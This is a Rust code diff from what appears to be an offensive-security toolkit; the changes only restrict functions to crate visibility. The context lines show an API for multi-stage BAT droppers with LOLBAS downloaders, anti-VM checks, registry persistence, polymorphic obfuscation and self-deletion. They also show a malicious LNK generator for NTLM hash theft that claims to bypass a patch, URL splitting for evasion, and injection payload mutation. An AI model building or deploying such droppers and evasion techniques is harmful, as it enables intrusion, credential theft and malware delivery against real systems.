@@ -22,7 +22,7 @@ use std::path::Path;
 
 /// Supported encoding types for payload transformation
 #[derive(Debug, Clone)]
-pub enum EncodingType {
+pub(crate) enum EncodingType {
     Base16,
     Base32,
     Base32Hex,
@@ -35,7 +35,7 @@ pub enum EncodingType {
 }
 
 impl EncodingType {
-    pub fn from_choice(choice: &str) -> Option<Self> {
+    pub(crate) fn from_choice(choice: &str) -> Option<Self> {
         match choice {
             "1" => Some(EncodingType::Base16),
             "2" => Some(EncodingType::Base32),
@@ -51,7 +51,7 @@ impl EncodingType {
         }
     }
 
-    pub fn name(&self) -> &str {
+    pub(crate) fn name(&self) -> &str {
         match self {
             EncodingType::Base16 => "Base16 (Hex)",
             EncodingType::Base32 => "Base32 (RFC 4648)",
@@ -65,7 +65,7 @@ impl EncodingType {
         }
     }
 
-    pub fn description(&self) -> &str {
+    pub(crate) fn description(&self) -> &str {
         match self {
             EncodingType::Base16 => "Hexadecimal encoding (0-9, A-F)",
             EncodingType::Base32 => "Base32 with A-Z, 2-7",
@@ -81,7 +81,7 @@ impl EncodingType {
 }
 
 /// Apply a chain of encodings to input data
-pub fn apply_encodings(input: &[u8], encodings: &[EncodingType]) -> Result<String> {
+pub(crate) fn apply_encodings(input: &[u8], encodings: &[EncodingType]) -> Result<String> {
     if encodings.is_empty() {
         return String::from_utf8(input.to_vec())
             .context("Input contains invalid UTF-8 and no encoding was specified");
@@ -107,17 +107,17 @@ pub fn apply_encodings(input: &[u8], encodings: &[EncodingType]) -> Result<Strin
     String::from_utf8(data).context("Final encoding produced invalid UTF-8")
 }
 
-pub fn encode_base16(data: &[u8]) -> String {
+pub(crate) fn encode_base16(data: &[u8]) -> String {
     // Use native hex encoder (uppercase for base16 convention)
     crate::native::hex::encode(data).to_uppercase()
 }
 
-pub fn encode_url(text: &str) -> String {
+pub(crate) fn encode_url(text: &str) -> String {
     // Delegate to native URL encoder, convert Cow to owned String
     crate::native::url_encoding::encode(text).into_owned()
 }
 
-pub fn encode_shell_escape(text: &str) -> String {
+pub(crate) fn encode_shell_escape(text: &str) -> String {
     let mut result = String::with_capacity(text.len().saturating_mul(2));
     for c in text.chars() {
         match c {
@@ -138,7 +138,7 @@ pub fn encode_shell_escape(text: &str) -> String {
     result
 }
 
-pub fn encode_html(text: &str) -> String {
+pub(crate) fn encode_html(text: &str) -> String {
     let mut result = String::with_capacity(text.len().saturating_mul(5));
     for c in text.chars() {
         match c {
@@ -159,7 +159,7 @@ const ZERO_WIDTH_CHARS: [char; 8] = [
     '\u{200B}', '\u{200C}', '\u{200D}', '\u{200E}', '\u{200F}', '\u{2060}', '\u{FEFF}', '\u{034F}',
 ];
 
-pub fn encode_zero_width(data: &[u8]) -> String {
+pub(crate) fn encode_zero_width(data: &[u8]) -> String {
     let total_bits = u64::try_from(data.len())
         .unwrap_or(u64::MAX)
         .saturating_mul(8);
@@ -193,7 +193,7 @@ pub fn encode_zero_width(data: &[u8]) -> String {
 /// bits MSB-first into bytes. The encoder may leave 0–2 trailing padding bits
 /// on the last symbol; those are dropped by the `floor(3*symbols / 8)` byte
 /// count and never become part of the output.
-pub fn decode_zero_width(text: &str) -> Vec<u8> {
+pub(crate) fn decode_zero_width(text: &str) -> Vec<u8> {
     let cap = text.chars().count() * 3 / 8;
     let mut result = Vec::with_capacity(cap);
     let mut buffer: u32 = 0;
@@ -221,7 +221,7 @@ pub fn decode_zero_width(text: &str) -> Vec<u8> {
     result
 }
 
-pub fn visualize_zero_width(text: &str) -> String {
+pub(crate) fn visualize_zero_width(text: &str) -> String {
     let mut result = String::with_capacity(text.len().saturating_mul(5));
     for ch in text.chars() {
         match ch {
@@ -265,7 +265,7 @@ fn split_at_boundary(s: &str, mid: usize) -> (&str, &str) {
 }
 
 /// Split a URL into two base64-encoded halves for evasion
-pub fn base64_split_encode(url: &str) -> Result<(String, String)> {
+pub(crate) fn base64_split_encode(url: &str) -> Result<(String, String)> {
     if url.is_empty() {
         anyhow::bail!("URL must not be empty");
     }
@@ -277,7 +277,11 @@ pub fn base64_split_encode(url: &str) -> Result<(String, String)> {
 }
 
 /// Generate a multi-stage BAT payload chain
-pub fn write_bat_payload_chain(stage1_path: &str, url: &str, output_ps1: &str) -> Result<()> {
+pub(crate) fn write_bat_payload_chain(
+    stage1_path: &str,
+    url: &str,
+    output_ps1: &str,
+) -> Result<()> {
     if stage1_path.contains("..") {
         anyhow::bail!(
             "stage1_path must not contain path traversal (..): {}",
@@ -396,7 +400,7 @@ exit
 
 /// Create a malicious LNK file for NTLM hash disclosure
 /// Uses local icon (shell32.dll) + remote target to bypass CVE-2025-50154 patch
-pub fn create_malicious_lnk(
+pub(crate) fn create_malicious_lnk(
     output_path: &Path,
     smb_ip: &str,
     smb_share: &str,
@@ -485,7 +489,7 @@ fn create_lnk_binary(output_path: &Path, target_path: &str, icon_location: &str)
 
 /// Download method for dropper payloads (LOLBAS)
 #[derive(Debug, Clone, Copy, PartialEq)]
-pub enum DownloadMethod {
+pub(crate) enum DownloadMethod {
     PowerShell,
     Certutil,
     Bitsadmin,
@@ -494,7 +498,7 @@ pub enum DownloadMethod {
 }
 
 impl DownloadMethod {
-    pub fn from_str(s: &str) -> Option<Self> {
+    pub(crate) fn from_str(s: &str) -> Option<Self> {
         match s.to_lowercase().as_str() {
             "ps" | "powershell" => Some(Self::PowerShell),
             "cert" | "certutil" => Some(Self::Certutil),
@@ -505,24 +509,24 @@ impl DownloadMethod {
         }
     }
 
-    pub fn options() -> &'static str {
+    pub(crate) fn options() -> &'static str {
         "PowerShell [default], Certutil, Bitsadmin, Curl, Wget"
     }
 }
 
 /// Context for polymorphic variable generation
-pub struct DropperContext {
+pub(crate) struct DropperContext {
     pub vars: HashMap<String, String>,
 }
 
 impl DropperContext {
-    pub fn new() -> Self {
+    pub(crate) fn new() -> Self {
         Self {
             vars: HashMap::new(),
         }
     }
 
-    pub fn get(&mut self, key: &str) -> String {
+    pub(crate) fn get(&mut self, key: &str) -> String {
         if let Some(val) = self.vars.get(key) {
             val.clone()
         } else {
@@ -532,7 +536,7 @@ impl DropperContext {
         }
     }
 
-    pub fn rand_var_name(&self) -> String {
+    pub(crate) fn rand_var_name(&self) -> String {
         let mut rng = rng();
         let charset: Vec<char> = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz"
             .chars()
@@ -567,7 +571,7 @@ const DECOY_FILES: &[&str] = &[
 ];
 
 /// Generate anti-VM / anti-sandbox BAT checks
-pub fn build_anti_vm(ctx: &mut DropperContext) -> String {
+pub(crate) fn build_anti_vm(ctx: &mut DropperContext) -> String {
     let uptime = ctx.get("uptime");
     let boot = ctx.get("boot");
     let now = ctx.get("now");
@@ -607,7 +611,7 @@ pub fn build_anti_vm(ctx: &mut DropperContext) -> String {
 }
 
 /// Generate a download command using the selected LOLBAS method
-pub fn build_downloader(method: DownloadMethod, url: &str, outfile: &str) -> String {
+pub(crate) fn build_downloader(method: DownloadMethod, url: &str, outfile: &str) -> String {
     // Escape for PowerShell single-quoted strings (doubling is the only valid escape).
     let safe_url = url.replace('\'', "''");
     let safe_outfile = outfile.replace('\'', "''");
@@ -640,7 +644,7 @@ pub fn build_downloader(method: DownloadMethod, url: &str, outfile: &str) -> Str
 }
 
 /// Build Stage 3 (persistence + execution) BAT content
-pub fn build_narutto_stage3(ctx: &mut DropperContext, ps1_name: &str) -> String {
+pub(crate) fn build_narutto_stage3(ctx: &mut DropperContext, ps1_name: &str) -> String {
     let reg_name = ctx.get("reg_persist");
     let antivm = build_anti_vm(ctx);
 
@@ -668,7 +672,7 @@ exit
 }
 
 /// Build Stage 2 (downloader) BAT content
-pub fn build_narutto_stage2(
+pub(crate) fn build_narutto_stage2(
     ctx: &mut DropperContext,
     method: DownloadMethod,
     url: &str,
@@ -725,7 +729,7 @@ exit
 }
 
 /// Build Stage 1 (entry point dropper) BAT content
-pub fn build_narutto_stage1(
+pub(crate) fn build_narutto_stage1(
     ctx: &mut DropperContext,
     method: DownloadMethod,
     url_payload: &str,
@@ -816,7 +820,7 @@ exit
 // ============================================================================
 
 /// Parse delay string like "5m" or "2d" into minutes
-pub fn parse_delay(input: &str) -> Result<u32> {
+pub(crate) fn parse_delay(input: &str) -> Result<u32> {
     let lower = input.to_lowercase();
     if let Some(mins) = lower.strip_suffix('m') {
         mins.parse()
@@ -837,7 +841,7 @@ pub fn parse_delay(input: &str) -> Result<u32> {
 }
 
 /// Generate a random alphanumeric string
-pub fn random_string(len: usize) -> String {
+pub(crate) fn random_string(len: usize) -> String {
     let charset = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789";
     let mut rng = rng();
     (0..len)
@@ -846,7 +850,7 @@ pub fn random_string(len: usize) -> String {
 }
 
 /// Generate a random uppercase variable name for BAT obfuscation
-pub fn random_var() -> String {
+pub(crate) fn random_var() -> String {
     let charset = b"ABCDEFGHIJKLMNOPQRSTUVWXYZ";
     let mut rng = rng();
     let len = rng.random_range(4..8);
@@ -856,7 +860,7 @@ pub fn random_var() -> String {
 }
 
 /// Generate random junk BAT comments for obfuscation
-pub fn generate_junk_comments() -> String {
+pub(crate) fn generate_junk_comments() -> String {
     let mut rng = rng();
     let count = rng.random_range(3..7);
     let mut s = String::new();
@@ -869,7 +873,7 @@ pub fn generate_junk_comments() -> String {
 }
 
 /// Escape special characters for BAT echo commands
-pub fn escape_bat_echo(content: &str) -> String {
+pub(crate) fn escape_bat_echo(content: &str) -> String {
     content
         .lines()
         .map(|line| {
@@ -889,7 +893,7 @@ pub fn escape_bat_echo(content: &str) -> String {
 }
 
 /// Configuration for a polymorph 3-stage dropper.
-pub struct PolymorphConfig<'a> {
+pub(crate) struct PolymorphConfig<'a> {
     pub command: &'a str,
     pub delay1_mins: u32,
     pub delay2_mins: u32,
@@ -901,7 +905,7 @@ pub struct PolymorphConfig<'a> {
 }
 
 /// Build the complete polymorph 3-stage dropper content
-pub fn build_polymorph_dropper(cfg: &PolymorphConfig<'_>) -> String {
+pub(crate) fn build_polymorph_dropper(cfg: &PolymorphConfig<'_>) -> String {
     let PolymorphConfig {
         command,
         delay1_mins,
@@ -1011,7 +1015,7 @@ del "%~f0" >nul 2>&1
 
 /// Category of payload — determines which mutations are applicable
 #[derive(Debug, Clone, Copy, PartialEq)]
-pub enum PayloadCategory {
+pub(crate) enum PayloadCategory {
     SQLi,
     NoSQLi,
     CMDi,
@@ -1020,7 +1024,7 @@ pub enum PayloadCategory {
 
 /// Configuration for mutation behavior
 #[derive(Debug, Clone)]
-pub struct MutatorConfig {
+pub(crate) struct MutatorConfig {
     pub depth: usize,
     pub max_variants_per_seed: usize,
     pub max_total: usize,
@@ -1042,7 +1046,7 @@ impl Default for MutatorConfig {
 
 /// Generate mutated payloads from seeds.
 /// Returns deduplicated set of all unique payloads (seeds + mutations).
-pub fn mutate_payloads(
+pub(crate) fn mutate_payloads(
     seeds: &[String],
     category: PayloadCategory,
     config: &MutatorConfig,
